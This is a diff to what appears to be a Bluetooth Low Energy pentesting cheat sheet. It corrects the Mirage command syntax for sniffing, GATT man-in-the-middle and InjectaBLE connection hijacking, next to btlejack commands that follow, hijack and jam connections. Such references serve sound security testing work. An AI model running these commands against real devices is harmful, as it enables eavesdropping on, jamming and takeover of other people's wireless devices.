@@ -86,7 +86,8 @@ btlejack -c AA:BB:CC:DD:EE:FF      # sniff new connections to a device
 btlejack -f 0x9c68fd30             # follow a connection by its access address
 
 # Mirage (nRF52840 ButteRFly) — modular sniff/MitM/inject
-sudo mirage "ble_sniff|SCENARIO=...|INTERFACE=microbit0|TARGET=AA:BB:CC:DD:EE:FF"
+# syntax: mirage <module>[|<module>...] PARAM=value ...   (pipes chain modules; params are separate args)
+sudo mirage ble_sniff INTERFACE=microbit0 SNIFFING_MODE=newConnections TARGET=AA:BB:CC:DD:EE:FF PCAP_FILE=conn.pcap
 ```
 
 Open captures in Wireshark (BLE dissectors). If an **LE Legacy pairing** was captured, decrypt it (next section).
@@ -115,7 +116,7 @@ node advertise.js -a devices/AA-BB-CC-DD-EE-FF  # clone advertises to the victim
 # traffic: victim-central <-> clone <-> real-peripheral; read/modify every GATT op in between
 
 # Mirage GATT MitM (slave+master chaining)
-sudo mirage "ble_mitm|INTERFACE1=hci0|INTERFACE2=hci1|TARGET=AA:BB:CC:DD:EE:FF"
+sudo mirage ble_mitm INTERFACE1=hci0 INTERFACE2=hci1 TARGET=AA:BB:CC:DD:EE:FF   # INTERFACE1 must allow BD_ADDR change
 ```
 
 Works whenever the app enforces **no transport authentication** (the common case).
@@ -128,7 +129,9 @@ btlejack -f 0x9c68fd30 -t              # follow + hijack an existing connection
 btlejack -f 0x9c68fd30 -j              # jam the connection (force reconnect -> re-sniff pairing)
 
 # Mirage InjectaBLE: inject arbitrary LL packets into an ESTABLISHED connection
-sudo mirage "ble_inject|INTERFACE=microbit0|TARGET_CONNECTION=<AA>|..."
+# (implemented in ble_sniff on a ButteRFly nRF52840 interface, not a separate module)
+sudo mirage ble_sniff INTERFACE=butterfly0 SNIFFING_MODE=newConnections TARGET=AA:BB:CC:DD:EE:FF HIJACKING_MASTER=yes  # take central role
+sudo mirage ble_sniff INTERFACE=butterfly0 SNIFFING_MODE=newConnections TARGET=AA:BB:CC:DD:EE:FF MITMING=yes        # InjectaBLE MitM
 ```
 
 ## 7. Replay & unauthenticated writes (the #1 real-world finding)
